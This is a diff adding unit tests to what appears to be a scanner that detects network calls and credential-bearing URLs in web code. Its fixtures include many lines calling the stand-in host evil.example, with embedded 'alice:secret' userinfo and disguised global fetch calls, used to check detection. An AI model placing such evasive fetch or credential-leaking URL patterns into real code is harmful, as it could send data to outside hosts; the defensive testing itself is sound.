@@ -3691,3 +3691,205 @@ class CodexReview8094a5a(unittest.TestCase):
             with self.subTest(text=text):
                 self.assertEqual(self.clean(rel, text), 1)
                 (self.repo / rel).unlink()
+
+
+class CodexReview0defa41(unittest.TestCase):
+    """Codex's code and security reviews of 0defa41, and Copilot's last three findings on c6c400b:
+    each finding's must-flag cases, decoys and growth."""
+    setUp, write, run_module, flags, clean = (OfflinePromise.setUp, OfflinePromise.write, OfflinePromise.run_module,
+                                              OfflinePromise.flags, OfflinePromise.clean)
+
+    def grows_linearly(self, run, small=4000, factor=8):
+        """run(n) must not cost much more than factor times as much on factor times the input (a
+        quadratic one costs factor squared). The best of three, so a busy machine doesn't fail it."""
+        def cost(n):
+            best = float("inf")
+            for _ in range(3):
+                start = time.perf_counter()
+                run(n)
+                best = min(best, time.perf_counter() - start)
+            return best
+        self.assertLess(cost(small * factor), max(cost(small) * factor * 3, 0.1))
+
+    def test_no_userinfo_character_lets_a_credential_into_the_report(self):
+        # 4969411949 (P1): userinfo may hold ; , { } < > and spaces, and run past 512 characters.
+        long = "x" * 600
+        for rel, text in [("src/i.html", '<img src="https://alice:secret)rest;more@evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice:secret)a,b@evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice:secret){a}@evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice:secret more@evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice:secret>more@evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice:secret)' + long + '@evil.example/x">'),
+                          ("src/i.html", "<img src=https://alice:secret)rest;more@evil.example/x>"),
+                          ("src/i.html", '<img srcset="https://alice:secret)a;b@evil.example/x 2x">'),
+                          ("src/i.html", '<a ping="https://alice:secret)a;b@evil.example/x">a</a>'),
+                          ("src/s.css", "a{background:url('https://alice:secret);{b}@evil.example/a.png')}"),
+                          ("src/app.js", "import x from 'https://alice:secret),b@evil.example/x.js';\n"),
+                          ("src/app.js", "new Worker('https://alice:secret\\'b@evil.example/x.js');\n")]:
+            with self.subTest(text=text[:70]):
+                message = self.flags(rel, text, "absolute-url userinfo@evil.example")
+                for secret in ("alice", "secret"):
+                    self.assertNotIn(secret, message)
+                (self.repo / rel).unlink()
+
+    def test_an_authority_that_cannot_be_read_names_nothing(self):
+        # A port is digits: anything else after the ":" may be a password whose "@" is elsewhere (a
+        # concatenation, an entity). So is a run whose end is out of reach.
+        for rel, text in [("src/app.js", "new Worker('https://alice:secret' + '@evil.example/x.js');\n"),
+                          ("src/i.html", '<img src="https://alice:secret&#64;evil.example/x">'),
+                          ("src/i.html", '<img src="https://alice)' + "x" * 9000 + '@evil.example/x">')]:
+            with self.subTest(text=text[:60]):
+                message = self.flags(rel, text, "absolute-url userinfo@")
+                for secret in ("alice", "secret"):
+                    self.assertNotIn(secret, message)
+                (self.repo / rel).unlink()
+
+    def test_ordinary_hosts_keep_their_names(self):
+        for rel, text, name in [
+                ("src/s.css", "a{background:url(https://cdn.example)}@media print{a{color:red}}", "cdn.example"),
+                ("src/s.css", "a{background:url( https://cdn.example );}@font-face{x:y}", "cdn.example"),
+                ("src/s.css", "@import 'https://cdn.example';@media print{a{color:red}}", "cdn.example"),
+                ("src/i.html", '<a href="https://cdn.example">@me</a>', "cdn.example"),
+                ("src/i.html", "<a href=https://cdn.example>@me</a>", "cdn.example"),
+                ("src/i.html", '<img src="https://cdn.example" alt="@me">', "cdn.example"),
+                ("src/i.html", '<img src="http://localhost:8000/x">', "localhost:8000"),
+                ("src/i.html", '<img src="http://[::1]:8000/x">', "[::1]:8000"),
+                ("src/app.js", "import x from 'https://cdn.example/@scope/x@1.2.3';\n", "cdn.example"),
+                ("src/app.js", "new Worker(`http://localhost:${port}/x.js`);\n", "localhost:${port}"),
+                ("src/a.py", "page = \"<img src=\\\"https://cdn.example\\\" alt=\\\"@me\\\">\"\n", "cdn.example"),
+                ("src/a.py", "page = f'<img src=\"http://127.0.0.1:{port}/x\">'\n", "127.0.0.1:{port}")]:
+            with self.subTest(text=text):
+                message = self.flags(rel, text, "absolute-url " + name)
+                self.assertNotIn("userinfo", message)
+                (self.repo / rel).unlink()
+
+    def test_reading_authorities_stays_linear(self):
+        self.grows_linearly(lambda n: kit._absolute_urls(")src=http:a" * n), 1000)
+        self.grows_linearly(lambda n: kit._absolute_urls("src='http:a " * n), 1000)
+        self.grows_linearly(lambda n: kit._absolute_urls('<img src="https://' + "[a]" * n + ':x">'), 1000)
+
+    def test_a_case_or_conditional_call_behind_nested_brackets_is_a_call(self):
+        # 4969411960: a nested group, or a conditional's ":", hid the enclosing "case" or "?".
+        for text in ["switch (x) { case f({a: 0}), fetch(u): break; }\n",
+                     "switch (x) { case {a: 0}.a, fetch(u): break; }\n",
+                     "switch (x) { case c ? 1 : 2, fetch(u): break; }\n",
+                     "switch (x) { case (() => { a(); return 1; })(), fetch(u): { break; } }\n",
+                     "const r = ok ? f({a: 0}) * fetch(u) : 0;\n",
+                     "const r = a ? b ? 1 : 2 * fetch(u) : 0;\n",
+                     "const r = a ? {b: 1}.b * fetch(u) : 0;\n"]:
+            with self.subTest(text=text):
+                self.flags("src/app.js", text, "fetch")
+                self.flags("src/app.ts", text, "src/app.ts: fetch")
+                (self.repo / "src/app.ts").unlink()
+
+    def test_members_after_nested_brackets_still_pass(self):
+        pad = ", ".join(f"key{i}: {i}" for i in range(200))
+        for rel, text in [("src/app.js", "const o = { a: f({b: 1}), fetch(id) { return id; } };\n"),
+                          ("src/app.js", "const o = { a: c ? {b: 1} : [2], fetch(id) { return id; } };\n"),
+                          ("src/app.js", "const o = { case: 1, fetch(id) { return id; } };\n"),
+                          ("src/app.js", "const o = { a: x.case, fetch(id) { return id; } };\n"),
+                          ("src/app.js", "switch (x) { case 0: o = { a: 1, fetch(id) { return id; } }; }\n"),
+                          ("src/app.js", "const o = { " + pad.replace(":", ": x +") + ", fetch(id) { return id; } };\n"),
+                          ("src/app.ts", "interface I { a?: string, b?(x): void, fetch(id): T }\n"),
+                          ("src/app.js", "class R { a() { return c ? 1 : 2; } *fetch(id) { yield id; } }\n")]:
+            with self.subTest(text=text[:80]):
+                self.assertEqual(self.clean(rel, text), 1)
+                (self.repo / rel).unlink()
+
+    def test_member_lists_stay_linear(self):
+        self.grows_linearly(lambda n: kit._offline_script("o = {" + "a: 1, fetch(id) {}, " * n + "};", False), 500)
+
+    def test_typescript_wrappers_on_a_global_receiver_fail(self):
+        # 4969498206: TypeScript erases "as", "satisfies", "!" and <T>, so the call is global fetch.
+        for text in ["(globalThis as any).fetch('https://evil.example');\n",
+                     "(window as Window).fetch(u);\n",
+                     "(globalThis!).fetch(u);\n",
+                     "(window as unknown as Record<string, any>).fetch(u);\n",
+                     "(globalThis as { x: (a: number) => void } & Window).fetch(u);\n",
+                     "((self) as any).fetch(u);\n",
+                     "((window as any)).fetch?.(u);\n",
+                     "(0, window as any).fetch(u);\n",
+                     "(window satisfies Window).fetch(u);\n",
+                     "(<any>window).fetch(u);\n",
+                     "(window.self as any).fetch(u);\n",
+                     "(window as any)!.fetch(u);\n",
+                     "(window as any)\n  .self.fetch(u);\n",
+                     "window!.fetch(u);\n",
+                     "window!.self!.fetch(u);\n"]:
+            with self.subTest(text=text):
+                self.flags("src/app.ts", text, "fetch")
+        (self.repo / "src/app.ts").unlink()
+        self.flags("src/App.vue", '<script lang="ts">(window as any).fetch(u)</script>', "fetch")
+
+    def test_wrapped_receiver_decoys_pass(self):
+        self.assertEqual(self.clean("src/app.ts", "(api as any).fetch(u);\n(repo!).fetch(u);\nrepo!.fetch(u);\n"
+                                    "(windows as any).fetch(u);\n(a.window as any).fetch(u);\n"
+                                    "(window as any).location.reload();\n(window.repo as Repo).fetch(u);\n"
+                                    "const w = (window as any).x; (store as Store).fetch();\n"), 1)
+
+    def test_wrapped_receivers_stay_linear(self):
+        self.grows_linearly(lambda n: kit._offline_script("(" * n + "window as any" + ")" * n + ".x;"
+                                                          + "(api as any).fetch(u);" * n, False), 500)
+
+    def test_parenthesized_top_level_this_is_the_global_object(self):
+        for source in ["(this).fetch(u);\n", "((this)).fetch('https://evil.example');\n", "( this )?.fetch(u);\n",
+                       "(0, this).fetch(u);\n", "if (a) { (this).fetch(u); }\n", "x = (this).fetch(u);\n",
+                       "void (this).fetch(u);\n", "if (ready) (this).fetch(u);\n", "this.window.fetch(u);\n", "(this).self.fetch(u);\n"]:
+            with self.subTest(source=source):
+                self.flags("src/a.js", source, "fetch")
+                (self.repo / "src/a.js").unlink()
+                self.flags("src/i.html", f"<script>{source}</script>", "fetch")
+                (self.repo / "src/i.html").unlink()
+
+    def test_parenthesized_this_decoys_pass(self):
+        for source in ["function f(){ return (this).fetch(u); }\n", "class C { m() { (this).fetch(u); } }\n",
+                       "wrap(this).fetch(u);\n", "wrap(a)(this).fetch(u);\n", "wrap((this)).fetch(u);\n", "(wrap(this)).fetch(u);\n",
+                       "this.api.fetch(u);\n", "(this.api).fetch(u);\n"]:
+            with self.subTest(source=source):
+                self.assertEqual(self.clean("src/a.js", source), 1)
+        self.assertEqual(self.clean("src/a.mjs", "(this).fetch(u);\n"), 2)
+
+    def test_same_origin_applies_to_a_top_level_this_fetch(self):
+        # Copilot 4962860290: this.fetch('/api/week') is window.fetch('/api/week').
+        self.config["same_origin_fetch"] = True
+        cases = [("src/a.js", "{}"), ("src/i.html", "<script>{}</script>"),
+                 ("src/i.html", '<script src="data:text/javascript,{}"></script>'),
+                 ("src/i.svg", '<svg xmlns="http://www.w3.org/2000/svg"><script>{}</script></svg>')]
+        for rel, page in cases:
+            for source in ["this.fetch('/api/week');", "this.fetch('/api/' + route);", "this.fetch('/api/week', o);"]:
+                with self.subTest(rel=rel, source=source):
+                    self.assertEqual(self.clean(rel, page.replace("{}", source.replace("+", "%2B") if "data:" in page
+                                                                  else source)), 1)
+            for source in ["this.fetch('https://evil.example');", "this.fetch('//evil.example');", "this.fetch(u);",
+                           "this.fetch('/' + host);", "this.fetch('/api/' + r ? u : v);", "g = this.fetch;",
+                           "this.fetch('/api/week'); this.fetch(u);"]:
+                with self.subTest(rel=rel, source=source):
+                    self.flags(rel, page.replace("{}", source.replace("+", "%2B") if "data:" in page else source), "fetch")
+            (self.repo / rel).unlink()
+        self.config["same_origin_fetch"] = False
+        self.flags("src/a.js", "this.fetch('/api/week');", "fetch")
+
+    def test_many_divisions_stay_linear(self):
+        # Copilot 4962859633: the scanned prefix was copied at every "/".
+        self.grows_linearly(lambda n: kit.code_only("a = b / c;\n" * n, False), 4000)
+        # A quote that opens no string (an apostrophe after a misread) must not restart the prefix.
+        self.grows_linearly(lambda n: kit.code_only("a = b / c; d'\n" * n, False), 4000)
+
+    def test_many_scripts_without_a_comment_close_stay_linear(self):
+        # Copilot 4962859929: each script searched the rest of the page for "-->".
+        def walk(body):
+            def run(n):
+                text, i = ("<script>" + body + "</script>") * n, 0
+                while (i := text.find("<script>", i)) >= 0:
+                    i = kit._script_data_end(text, i + 8)
+            return run
+        self.grows_linearly(walk("a"), 4000)
+        self.grows_linearly(walk("<!-- a"), 4000)
+
+    def test_script_escape_states_are_unchanged(self):
+        for text, rest in [("a</script>b", "</script>b"), ("<!-- <script> </script> --></script>b", "</script>b"),
+                           ("<!-- <script> --></script>b", "</script>b"), ("--> <!-- </script>b", "</script>b"),
+                           ("<!--> <script></script>b", "</script>b"), ("<!-- <script></script>b", ""),
+                           ("<!-- <script></script> </script>b", "</script>b"), ("<!-- x --> <script></script>b", "</script>b")]:
+            with self.subTest(text=text):
+                self.assertEqual(text[kit._script_data_end(text, 0):], rest)
